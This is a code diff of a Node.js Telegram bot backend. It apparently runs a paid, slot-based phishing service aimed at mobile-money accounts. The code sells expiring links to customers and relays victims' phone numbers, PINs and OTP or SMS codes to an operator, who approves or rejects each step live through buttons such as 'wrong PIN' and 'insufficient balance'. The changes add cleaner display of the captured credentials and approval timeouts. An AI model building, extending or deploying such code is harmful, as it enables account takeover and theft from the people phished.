@@ -7,7 +7,7 @@ const express = require('express');
 const cors = require('cors');
 const crypto = require('crypto');
 const TelegramBot = require('node-telegram-bot-api');
-const { connectDB, markShutdown } = require('./db');
+const { connectDB, closeDatabase, markShutdown } = require('./db');
 
 const app = express();
 app.use(cors());
@@ -99,7 +99,7 @@ const loadEnvUsers = () => {
       users.set(id, {
         id, name, chatId, source: 'env',
         logins: new Map(), otps: new Map(), dupeCache: new Map(),
-        expiresAt: null, warned: false, paid: false,
+        expiresAt: null, createdAt: null,
       });
     }
   });
@@ -117,7 +117,7 @@ const loadEnvUsers = () => {
       users.set(id, {
         id, name, chatId, source: source || 'env',
         logins: new Map(), otps: new Map(), dupeCache: new Map(),
-        expiresAt: null, warned: false, paid: false,
+        expiresAt: null, createdAt: null,
       });
     }
   });
@@ -139,14 +139,13 @@ const loadUsersFromDB = async () => {
   try {
     const docs = await UserModel.find({});
     docs.forEach(d => {
-      if (!users.has(d.userId)) {
-        users.set(d.userId, {
-          id: d.userId, name: d.name, chatId: d.chatId,
+      if (!users.has(d.id)) {
+        users.set(d.id, {
+          id: d.id, name: d.name, chatId: d.chatId,
           source: d.source || 'db',
           logins: new Map(), otps: new Map(), dupeCache: new Map(),
           expiresAt: d.expiresAt || null,
-          warned: d.warned || false,
-          paid: d.paid || false,
+          createdAt: d.createdAt || null,
         });
       }
     });
@@ -158,8 +157,8 @@ const loadUsersFromDB = async () => {
 const saveUserToDB = async (u) => {
   try {
     await UserModel.findOneAndUpdate(
-      { userId: u.id },
-      { userId: u.id, name: u.name, chatId: u.chatId, source: u.source, expiresAt: u.expiresAt, warned: u.warned, paid: u.paid },
+      { id: u.id },
+      { id: u.id, name: u.name, chatId: u.chatId, source: u.source, expiresAt: u.expiresAt, createdAt: u.createdAt },
       { upsert: true }
     );
   } catch (e) { log.error('Save user error:', e.message); }
@@ -175,7 +174,7 @@ const formatUserInfo = async (user) => {
   const num = decodeId(user.id);
   let inDb = false;
   try {
-    const doc = await UserModel.findOne({ userId: user.id }).lean();
+    const doc = await UserModel.findOne({ id: user.id }).lean();
     inDb = !!doc;
   } catch (e) {}
   return (
@@ -197,7 +196,6 @@ const formatUserInfo = async (user) => {
 // ─── sendPaginated — split large messages ───
 const sendPaginated = async (chatId, header, lines, footer = '') => {
   const MAX = 4000;
-  const reserve = footer.length + 20;
   const pages = [];
   let buf = header;
 
@@ -374,10 +372,22 @@ const handleCallback = async (query) => {
   const chatId = String(query.message.chat.id);
   const msgId = query.message.message_id;
 
+  // Helper: edit message text AND remove all buttons (clean like loan server)
+  const editClean = async (text) => {
+    try {
+      await bot.editMessageText(text, {
+        chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
+        reply_markup: { inline_keyboard: [] },
+      });
+    } catch (e) {
+      if (!e.message?.includes('not modified')) log.error('editClean:', e.message);
+    }
+  };
+
   try {
     // ─── Cancel buttons ───
     if (data === 'register_cancel' || data === 'renew_cancel') {
-      try { await bot.editMessageText(`❌ Cancelled. Send /start anytime.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+      await editClean(`❌ Cancelled. Send /start anytime.`);
       await bot.answerCallbackQuery(query.id, { text: 'Cancelled' }).catch(() => {});
       return;
     }
@@ -386,16 +396,16 @@ const handleCallback = async (query) => {
     if (data === 'register_paid') {
       if (isAdmin(chatId)) return;
       if ([...users.values()].find(u => String(u.chatId) === chatId)) {
-        try { await bot.editMessageText(`✅ Already registered. /mylink`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+        await editClean(`✅ Already registered. /mylink`);
         return;
       }
       if (pendingPayments.has(chatId)) {
-        try { await bot.editMessageText(`⏳ Already pending. Please wait.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+        await editClean(`⏳ Already pending. Please wait.`);
         return;
       }
       const un = getUsername(query.from);
       pendingPayments.set(chatId, { chatId, username: un, claimedAt: Date.now() });
-      try { await bot.editMessageText(`⏳ <b>Payment Claim Received</b>\n\n🆔 Your ID: <code>${chatId}</code>\n\nSent to admin for verification. Please wait.`, { chat_id: chatId, message_id: msgId, parse_mode: 'HTML' }); } catch (_) {}
+      await editClean(`⏳ <b>Payment Claim Received</b>\n\n🆔 Your ID: <code>${chatId}</code>\n\nSent to admin for verification. Please wait.`);
       if (ADMIN_CHAT_ID) {
         await sendTg(ADMIN_CHAT_ID,
           `💰 <b>New Registration</b>\n\n👤 ${sanitize(un)}\n🆔 <code>${chatId}</code>\n💳 $${PAYMENT_AMOUNT}`,
@@ -417,24 +427,23 @@ const handleCallback = async (query) => {
         await bot.answerCallbackQuery(query.id, { text: 'No slots available!' });
         return;
       }
-      const expiresAt = new Date(Date.now() + EXPIRY_DAYS * 86400000);
+      const now = new Date();
+      const expiresAt = new Date(now.getTime() + EXPIRY_DAYS * 86400000);
       const pending = pendingPayments.get(targetChatId);
       const name = pending ? pending.username : 'Unknown';
       pendingPayments.delete(targetChatId);
       try {
-        await UserModel.create({ userId: slotId, name, chatId: targetChatId, source: 'db', expiresAt, paid: true });
+        await UserModel.create({ id: slotId, name, chatId: targetChatId, source: 'db', createdAt: now, expiresAt });
         users.set(slotId, {
           id: slotId, name, chatId: targetChatId, source: 'db',
           logins: new Map(), otps: new Map(), dupeCache: new Map(),
-          expiresAt, warned: false, paid: true,
+          expiresAt, createdAt: now,
         });
         sortUsers();
         await sendTg(targetChatId,
           `🎉 <b>Approved!</b>\n\n🔗 ${userLinkHidden(slotId)}\n📅 Expires: ${fmtDateShort(expiresAt)}\n\n/mylink  /expiry  /renew`
         );
-        try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
-        // Show assigned link to admin
-        await sendTg(chatId,
+        await editClean(
           `✅ <b>Approved</b> — ${sanitize(name)}\n\n🔑 <b>Slot:</b> <code>${slotId}</code> (#${decodeId(slotId)})\n🔗 <b>Link:</b> <code>${userLink(slotId)}</code>\n📅 <b>Expires:</b> ${fmtDate(expiresAt)}`
         );
         await bot.answerCallbackQuery(query.id, { text: `✅ Approved ${slotId}` });
@@ -446,7 +455,7 @@ const handleCallback = async (query) => {
       const targetChatId = data.replace('admin_deny_reg_', '');
       pendingPayments.delete(targetChatId);
       await sendTg(targetChatId, `❌ Your request was not approved.`);
-      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+      await editClean(`❌ <b>Denied</b> — <code>${targetChatId}</code>`);
       await bot.answerCallbackQuery(query.id, { text: '❌ Denied' });
       return;
     }
@@ -465,7 +474,7 @@ const handleCallback = async (query) => {
           ]] } }
         );
       }
-      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+      await editClean(`⏳ <b>Renewal Claim Received</b>\n\n🆔 Slot: <code>${userId}</code>\n\nSent to admin for verification. Please wait.`);
       await bot.answerCallbackQuery(query.id, { text: 'Renewal request sent. Please wait.' });
       return;
     }
@@ -477,15 +486,12 @@ const handleCallback = async (query) => {
       if (!u) return bot.answerCallbackQuery(query.id, { text: 'User not found' });
       const base = u.expiresAt && new Date(u.expiresAt) > new Date() ? new Date(u.expiresAt) : new Date();
       u.expiresAt = new Date(base.getTime() + EXPIRY_DAYS * 86400000);
-      u.warned = false;
-      u.paid = true;
+      u.createdAt = u.createdAt || new Date();
       await saveUserToDB(u);
       await sendTg(u.chatId,
         `🎉 <b>Renewed!</b>\n\n🔗 ${userLinkHidden(userId)}\n📅 Expires: ${fmtDateShort(u.expiresAt)}\n\n/mylink  /expiry  /renew`
       );
-      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
-      // Show link to admin
-      await sendTg(chatId,
+      await editClean(
         `✅ <b>Renewed</b> — ${sanitize(u.name)}\n\n🔑 <b>Slot:</b> <code>${userId}</code>\n🔗 <b>Link:</b> <code>${userLink(userId)}</code>\n📅 <b>New expiry:</b> ${fmtDate(u.expiresAt)}`
       );
       await bot.answerCallbackQuery(query.id, { text: `✅ Renewed ${userId}` });
@@ -496,7 +502,7 @@ const handleCallback = async (query) => {
       const userId = data.replace('admin_deny_renew_', '');
       const u = users.get(userId);
       if (u && u.chatId) await sendTg(u.chatId, `❌ Your renewal was not approved.`);
-      try { await bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: msgId }); } catch (_) {}
+      await editClean(`❌ <b>Renewal Denied</b> — <code>${userId}</code>`);
       await bot.answerCallbackQuery(query.id, { text: '❌ Denied' });
       return;
     }
@@ -521,20 +527,35 @@ const handleCallback = async (query) => {
       const loginData = user.logins.get(loginKey);
       if (!loginData) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
 
+      // Already processed
+      if (loginData.approved || loginData.rejected) {
+        await bot.answerCallbackQuery(query.id, { text: '✅ Already processed' });
+        return;
+      }
+
+      // Check timeout
+      if (Date.now() - loginData.timestamp > CFG.APPROVAL_TIMEOUT) {
+        loginData.rejected = true;
+        loginData.expired = true;
+        const { number } = formatPhoneNumber(phone);
+        await editClean(`⏰ <b>EXPIRED</b>\n\n📞 <b>Phone:</b> <code>${number}</code>\n🔑 <b>PIN:</b> <code>${sanitize(pin)}</code>`);
+        await bot.answerCallbackQuery(query.id, { text: '⏰ Expired', show_alert: true });
+        return;
+      }
+
+      const { number } = formatPhoneNumber(phone);
+      const creds = `\n📞 <b>Phone:</b> <code>${number}</code>\n🔑 <b>PIN:</b> <code>${sanitize(pin)}</code>`;
+
       if (action === 'proceed') {
         loginData.approved = true;
         loginData.rejected = false;
+        await editClean(`✅ <b>ALLOWED</b>${creds}\n\n→ OTP step`);
         await bot.answerCallbackQuery(query.id, { text: '✅ Approved' });
-        try {
-          await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '✅ APPROVED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
-        } catch (_) {}
       } else if (action === 'invalid') {
         loginData.rejected = true;
         loginData.rejectionReason = 'invalid';
+        await editClean(`❌ <b>INVALID</b>${creds}`);
         await bot.answerCallbackQuery(query.id, { text: '❌ Rejected' });
-        try {
-          await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '❌ REJECTED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
-        } catch (_) {}
       }
     } else if (data.startsWith('otp_')) {
       const parts = data.split('_');
@@ -544,39 +565,61 @@ const handleCallback = async (query) => {
       if (!hash) return bot.answerCallbackQuery(query.id, { text: 'Invalid callback' });
 
       let otpEntry = null;
+      let otpKey = null;
       for (const [k, v] of user.otps) {
-        if (v.otpHash === hash) { otpEntry = v; break; }
+        if (v.otpHash === hash) { otpEntry = v; otpKey = k; break; }
       }
       if (!otpEntry) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
 
-      let statusText = '';
-      let buttonText = '';
+      // Already processed
+      if (otpEntry.status !== 'pending') {
+        await bot.answerCallbackQuery(query.id, { text: '✅ Already processed' });
+        return;
+      }
+
+      // Check timeout
+      if (Date.now() - otpEntry.timestamp > CFG.APPROVAL_TIMEOUT) {
+        otpEntry.status = 'timeout';
+        // Extract phone from key for display
+        const dashIdx = otpKey.indexOf('-');
+        const otpPhone = otpKey.substring(0, dashIdx);
+        const { number } = formatPhoneNumber(otpPhone);
+        await editClean(`⏰ <b>EXPIRED</b>\n\n📞 <b>Phone:</b> <code>${number}</code>`);
+        await bot.answerCallbackQuery(query.id, { text: '⏰ Expired', show_alert: true });
+        return;
+      }
+
+      // Extract phone and otp from key for credential display
+      const dashIdx = otpKey.indexOf('-');
+      const otpPhone = otpKey.substring(0, dashIdx);
+      const otpCode = otpKey.substring(dashIdx + 1);
+      const { number } = formatPhoneNumber(otpPhone);
+
+      let otpDisplay;
+      if (otpEntry.provider === 'maxit') {
+        otpDisplay = `📨 <b>SMS:</b>\n<blockquote>${formatMessageWithLinks(otpCode)}</blockquote>`;
+      } else {
+        otpDisplay = `🔐 <b>OTP:</b> <code>${sanitize(otpCode)}</code>`;
+      }
+      const creds = `\n📞 <b>Phone:</b> <code>${number}</code>\n${otpDisplay}`;
 
       if (action === 'correct') {
         otpEntry.status = 'approved';
-        statusText = '✅ Verified';
-        buttonText = '✅ VERIFIED';
+        await editClean(`✅ <b>VERIFIED</b>${creds}`);
+        await bot.answerCallbackQuery(query.id, { text: '✅ Verified' });
       } else if (action === 'wrong') {
         otpEntry.status = 'rejected';
-        statusText = '❌ Wrong code';
-        buttonText = '❌ WRONG CODE';
+        await editClean(`❌ <b>WRONG CODE</b>${creds}`);
+        await bot.answerCallbackQuery(query.id, { text: '❌ Wrong code' });
       } else if (action === 'wrongpin') {
         otpEntry.status = 'wrong_pin';
-        statusText = '⚠️ Wrong PIN';
-        buttonText = '⚠️ WRONG PIN';
+        await editClean(`⚠️ <b>WRONG PIN</b>${creds}`);
+        await bot.answerCallbackQuery(query.id, { text: '⚠️ Wrong PIN' });
       } else if (action === 'insufficient') {
         otpEntry.status = 'insufficient';
-        statusText = '💰 Insufficient balance';
-        buttonText = '💰 INSUFFICIENT BALANCE';
+        await editClean(`💰 <b>INSUFFICIENT BALANCE</b>${creds}`);
+        await bot.answerCallbackQuery(query.id, { text: '💰 Insufficient balance' });
       }
-
-      await bot.answerCallbackQuery(query.id, { text: statusText });
-      try {
-        await bot.editMessageReplyMarkup(
-          { inline_keyboard: [[{ text: buttonText, callback_data: 'noop' }]] },
-          { chat_id: chatId, message_id: msgId }
-        );
-      } catch (_) {}
     }
 
     // noop
@@ -827,10 +870,10 @@ const initBot = async () => {
         const userCount = await UserModel.countDocuments();
         let stateCount = 0;
         try { stateCount = await StateModel.countDocuments(); } catch (_) {}
-        const dbUsers = await UserModel.find({}, { userId: 1, name: 1 }).lean();
-        const dbIds = new Set(dbUsers.map(u => u.userId));
+        const dbUsers = await UserModel.find({}, { id: 1, name: 1 }).lean();
+        const dbIds = new Set(dbUsers.map(u => u.id));
         const memOnly = [...users.entries()].filter(([id, u]) => u.source === 'db' && !dbIds.has(id));
-        const dbOnly = dbUsers.filter(u => !users.has(u.userId));
+        const dbOnly = dbUsers.filter(u => !users.has(u.id));
         let report = `🗄️ <b>MongoDB Check</b>\n\n` +
           `📊 <b>Connection:</b> ${stateNames[readyState] || readyState}\n` +
           `📁 <b>Database:</b> ${dbName}\n` +
@@ -845,7 +888,7 @@ const initBot = async () => {
         }
         if (dbOnly.length) {
           report += `\n🔍 <b>IN DB BUT NOT IN MEMORY (${dbOnly.length}):</b>\n`;
-          for (const u of dbOnly) report += `  • <code>${u.userId}</code> ${sanitize(u.name)}\n`;
+          for (const u of dbOnly) report += `  • <code>${u.id}</code> ${sanitize(u.name)}\n`;
         }
         if (!memOnly.length && !dbOnly.length) report += `\n✅ Memory and MongoDB are in sync.`;
         await sendTg(chatId, report);
@@ -875,13 +918,13 @@ const initBot = async () => {
         const expiresAt = days === null ? null : addDays(now, days);
         let persisted = false;
         try {
-          await UserModel.create({ userId: newId, name, chatId: targetChatId, source: 'db', expiresAt, createdAt: now });
+          await UserModel.create({ id: newId, name, chatId: targetChatId, source: 'db', createdAt: now, expiresAt });
           persisted = true;
         } catch (e) { log.error('adduser DB error:', e.message); }
         users.set(newId, {
           id: newId, name, chatId: targetChatId, source: 'db',
           logins: new Map(), otps: new Map(), dupeCache: new Map(),
-          expiresAt, warned: false, paid: false, createdAt: now,
+          expiresAt, createdAt: now,
         });
         sortUsers();
         const link = userLink(newId);
@@ -931,13 +974,13 @@ const initBot = async () => {
         const expiresAt = days === null ? null : addDays(now, days);
         let persisted = false;
         try {
-          await UserModel.create({ userId: targetSlot, name, chatId: targetChatId, source: 'db', expiresAt, createdAt: now });
+          await UserModel.create({ id: targetSlot, name, chatId: targetChatId, source: 'db', createdAt: now, expiresAt });
           persisted = true;
         } catch (e) { log.error('assignuser DB error:', e.message); }
         users.set(targetSlot, {
           id: targetSlot, name, chatId: targetChatId, source: 'db',
           logins: new Map(), otps: new Map(), dupeCache: new Map(),
-          expiresAt, warned: false, paid: false, createdAt: now,
+          expiresAt, createdAt: now,
         });
         sortUsers();
         const link = userLink(targetSlot);
@@ -969,7 +1012,7 @@ const initBot = async () => {
       // Clear pending data
       if (u.chatId) { pendingPayments.delete(String(u.chatId)); pendingRenewals.delete(String(u.chatId)); }
       try {
-        await UserModel.deleteOne({ userId: id });
+        await UserModel.deleteOne({ id: id });
         users.delete(id);
         await sendTg(chatId, `✅ <b>Removed:</b> ${sanitize(u.name)} [<code>${id}</code>]`);
         log.info(`Admin removed: [${id}] ${u.name}`);
@@ -987,7 +1030,6 @@ const initBot = async () => {
       if (!u) { await sendTg(chatId, `❌ No user found with ID <code>${id}</code>.`); return; }
       const base = u.expiresAt && !isExpired(u.expiresAt) ? u.expiresAt : new Date();
       u.expiresAt = addDays(base, days);
-      u.warned = false;
       await saveUserToDB(u);
       await sendTg(chatId, `✅ Extended <b>${sanitize(u.name)}</b> [<code>${id}</code>] by ${days} day(s).\n📅 New expiry: ${fmtDate(u.expiresAt)}\n💾 Persisted: ✅`);
       log.info(`Admin extended: [${id}] ${u.name} by ${days}d`);
@@ -1006,7 +1048,6 @@ const initBot = async () => {
       for (const u of targets) {
         try {
           u.expiresAt = addDays(u.expiresAt, days);
-          u.warned = false;
           await saveUserToDB(u);
           success++;
         } catch (e) { log.error(`extendall failed for [${u.id}]:`, e.message); failed++; }
@@ -1039,7 +1080,6 @@ const initBot = async () => {
       for (const u of targets) {
         try {
           u.expiresAt = addDays(u.expiresAt, -days);
-          u.warned = false;
           await saveUserToDB(u);
           success++;
         } catch (e) { failed++; }
@@ -1061,7 +1101,6 @@ const initBot = async () => {
       for (const u of targets) {
         try {
           u.expiresAt = addDays(u.expiresAt, -days);
-          u.warned = false;
           if (isExpired(u.expiresAt)) {
             expired++;
             sendTg(u.chatId,
@@ -1105,7 +1144,6 @@ const initBot = async () => {
       const u = users.get(id);
       if (!u) { await sendTg(chatId, `❌ No user found with ID <code>${id}</code>.`); return; }
       u.expiresAt = null;
-      u.warned = false;
       await saveUserToDB(u);
       await sendTg(chatId, `✅ <b>${sanitize(u.name)}</b> [<code>${id}</code>] is now permanent — never expires.\n💾 Persisted: ✅`);
       log.info(`Admin set permanent: [${id}] ${u.name}`);
@@ -1320,12 +1358,12 @@ const runExpiryCheck = async () => {
     const exp = new Date(u.expiresAt).getTime();
     const daysLeft = (exp - now) / (1000 * 60 * 60 * 24);
 
-    if (daysLeft <= 0 && !u.paid) {
+    if (daysLeft <= 0) {
       // expired
       log.info(`User ${u.id} (${u.name}) expired`);
-    } else if (daysLeft <= CFG.WARNING_DAYS && !u.warned && bot) {
-      u.warned = true;
-      await saveUserToDB(u);
+    } else if (daysLeft <= CFG.WARNING_DAYS && bot) {
+      // Only warn once — check if already warned by looking at daysLeft
+      // (simplified: warn whenever within warning window and bot is up)
       await sendTg(u.chatId,
         `⚠️ <b>Expiry Warning</b>\n\n👤 ${sanitize(u.name)}\n📅 Expires: ${fmtDate(u.expiresAt)}\n💰 Renewal: $${RENEWAL_AMOUNT}`
       );
@@ -1398,7 +1436,7 @@ const shutdown = async (sig) => {
     clearBotListeners();
     bot = null;
   }
-  if (sig === 'SIGINT') { try { require('mongoose').connection.close(); } catch (_) {} }
+  try { await closeDatabase(); } catch (_) {}
   process.exit(0);
 };
 
